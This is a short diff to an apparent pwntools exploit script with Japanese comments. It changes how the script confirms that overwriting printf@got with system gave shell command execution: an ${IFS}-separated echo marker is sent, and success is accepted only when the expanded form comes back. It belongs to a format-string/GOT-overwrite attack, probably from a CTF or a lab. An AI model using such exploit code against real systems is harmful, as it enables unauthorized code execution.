@@ -67,14 +67,18 @@ def run() -> bool:
     io.sendline(payload)
     time.sleep(0.4)
     try:
-        io.sendline(b"echo${IFS}" + MARKER)
+        # 出力形と入力形を分ける: shell は ${IFS} を空白に展開するので、
+        # 成功時の出力は「MARKER OK」、失敗時の echo は「echo${IFS}MARKER${IFS}OK」。
+        io.sendline(b"echo${IFS}" + MARKER + b"${IFS}OK")
         time.sleep(0.5)
         out = io.recvrepeat(1.0)
     except EOFError:
         out = b""
     io.close()
 
-    if MARKER not in out:
+    # 失敗時は printf(buf) が "echo${IFS}PWNED_...${IFS}OK" をそのまま出す。
+    # 展開後の形（マーカー + 空白 + OK）だけを成功とみなす。
+    if MARKER + b" OK" not in out:
         log.failure(f"GOT 書き換えが効いていない: {out[-120:]!r}")
         return False
     log.info("printf@got を system にしたら、次の入力がシェルで実行された")
